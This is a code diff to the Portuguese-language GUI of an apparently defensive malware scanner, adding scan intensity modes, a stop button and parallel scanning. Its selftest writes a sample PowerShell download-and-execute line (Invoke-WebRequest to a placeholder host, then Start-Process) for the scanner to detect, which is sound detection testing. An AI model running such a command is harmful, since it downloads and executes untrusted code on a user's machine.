@@ -9,6 +9,7 @@ from pathlib import Path
 from tkinter import filedialog, messagebox, ttk
 
 from .. import __version__
+from ..parallel import MODE_LABELS, MODES, mode_settings
 from ..credentials import delete_key, load_key, save_key
 from . import core
 
@@ -89,7 +90,21 @@ class AgentApp:
         self.btn_panel = ttk.Button(bar, text="Abrir no painel", command=self.open_panel,
                                     state="disabled")
         self.btn_panel.pack(side="left")
+        self.btn_stop = ttk.Button(bar, text="Parar", command=self.stop_scan, state="disabled")
+        self.btn_stop.pack(side="left", padx=6)
         ttk.Button(bar, text="Chave abuse.ch…", command=self.change_key).pack(side="right")
+
+        modes = ttk.Frame(root, padding=(12, 8, 12, 0))
+        modes.pack(fill="x")
+        ttk.Label(modes, text="Intensidade:").pack(side="left")
+        self.mode = tk.StringVar(value=self.cfg.get("mode", "suave"))
+        for m in MODES:
+            ttk.Radiobutton(modes, text=MODE_LABELS[m], value=m, variable=self.mode,
+                            command=self._save_opts).pack(side="left", padx=(8, 0))
+        self.mode_hint = tk.StringVar()
+        ttk.Label(modes, textvariable=self.mode_hint, foreground="#666").pack(side="left", padx=12)
+        self._update_mode_hint()
+        self.stop_event = threading.Event()
 
         opts = ttk.Frame(root, padding=(12, 6))
         opts.pack(fill="x")
@@ -133,7 +148,17 @@ class AgentApp:
         key = "chave salva" if load_key() else "sem chave"
         self.status.set(f"{base} · abuse.ch: {key}")
 
+    def _update_mode_hint(self):
+        m = self.mode.get()
+        workers, _ = mode_settings(m)
+        hints = {"suave": "1 processo em segundo plano; o PC continua leve",
+                 "equilibrado": f"{workers} processos, prioridade abaixo do normal",
+                 "rapido": f"{workers} processos, prioridade normal; pode deixar o PC lento"}
+        self.mode_hint.set(hints[m])
+
     def _save_opts(self):
+        self.cfg["mode"] = self.mode.get()
+        self._update_mode_hint()
         self.cfg["open_panel"] = self.open_after.get()
         self.cfg["mask_paths"] = self.mask.get()
         core.save_config(self.cfg)
@@ -143,6 +168,7 @@ class AgentApp:
         state = "disabled" if busy else "normal"
         self.btn_scan.config(state=state)
         self.btn_db.config(state=state)
+        self.btn_stop.config(state="normal" if busy else "disabled")
         (self.progress.start if busy else self.progress.stop)(12)
 
     def run_in_thread(self, func, *args):
@@ -214,23 +240,34 @@ class AgentApp:
         self.cfg["last_folder"] = str(folder)
         core.save_config(self.cfg)
         self.btn_panel.config(state="disabled")
-        self.write(f"\nEscaneando {folder}…\n", "dim")
-        counter = {"n": 0}
+        mode = self.mode.get()
+        self.write(f"\nEscaneando {folder} (modo {MODE_LABELS[mode].lower()})…\n", "dim")
+        self.stop_event.clear()
+        counter = {"n": 0, "flagged": 0}
 
         def on_file(result):
             counter["n"] += 1
+            counter["flagged"] += bool(result.findings)
             if counter["n"] % 25 == 0:
-                self.events.put(("file", f"{counter['n']} arquivo(s)… {result.path}"))
+                self.events.put(("file", f"{counter['n']} arquivo(s), {counter['flagged']} "
+                                         f"suspeito(s)… {result.path}"))
 
         def work():
-            report, elapsed = core.run_scan(folder, on_file)
+            report, elapsed = core.run_scan(folder, on_file, mode, self.stop_event)
             path = core.save_report(report, elapsed)
             link = core.panel_link(report, elapsed, self.cfg)
             return lambda: self.scan_finished(report, elapsed, path, link)
         self.run_in_thread(work)
 
+    def stop_scan(self):
+        self.stop_event.set()
+        self.btn_stop.config(state="disabled")
+        self.write("Parando… (terminando os arquivos que já estavam em análise)\n", "dim")
+
     def scan_finished(self, report, elapsed, path, link):
         self.refresh_status()
+        if report.cancelled:
+            self.write("Scan interrompido: o resultado abaixo é parcial.\n", "medium")
         flagged = sorted(report.flagged, key=lambda f: min(
             SEV_ORDER.get(x.get("severity"), 9) for x in f.findings))
         for f in flagged:
@@ -264,10 +301,15 @@ def selftest() -> int:
         f = Path(tmp) / "x.ps1"
         f.write_text("Invoke-WebRequest https://exemplo.invalid/a -OutFile a.exe\nStart-Process a.exe")
         ok = any(x["rule"].endswith("Script_Download_And_Execute") for x in engine.scan_file(f))
+        from ..parallel import scan_parallel
+        report = scan_parallel(Path(tmp), workers=2, priority="low")
+        ok = ok and len(report.flagged) == 1
     return 0 if ok and len(engine.list_rules()) >= 4 else 1
 
 
 def main() -> None:
+    import multiprocessing
+    multiprocessing.freeze_support()  # obrigatório no .exe para os processos do scan
     if "--selftest" in sys.argv:
         sys.exit(selftest())
     root = tk.Tk()
